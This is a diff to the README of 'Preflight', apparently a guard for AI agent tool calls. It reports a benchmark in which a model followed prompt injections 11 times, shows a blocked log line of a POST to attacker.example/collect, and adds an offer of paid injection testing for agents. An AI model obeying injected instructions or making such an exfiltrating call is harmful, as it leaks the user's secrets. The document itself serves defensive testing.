@@ -30,6 +30,15 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 
 The model followed the injection 11 times. With Preflight in front of the tools, none of those calls ran. Raw rows: `bench/results-qwen3-8b.json`.
 
+## Have your agent tested
+
+If your agent reads files, runs commands or calls APIs on a machine that holds secrets, I'll run the same attack matrix against it: 32 held-out injections plus attacks written for your tools.
+
+- **Injection test run: $500, report in 48 hours.** Which attacks your agent followed, which calls would have executed, and a Preflight policy that blocks them.
+- **One-week audit: $5K.** I find where your agent fails without telling you, turn each failure into an automated test, and hand over the harness.
+
+To start, [open an issue](https://github.com/bradyuan/preflight/issues/new?title=Test%20run%20request) with your agent's tool list. Nothing private goes in the issue; we'll move to email.
+
 ## What it checks
 | Tool | Rules |
 |---|---|
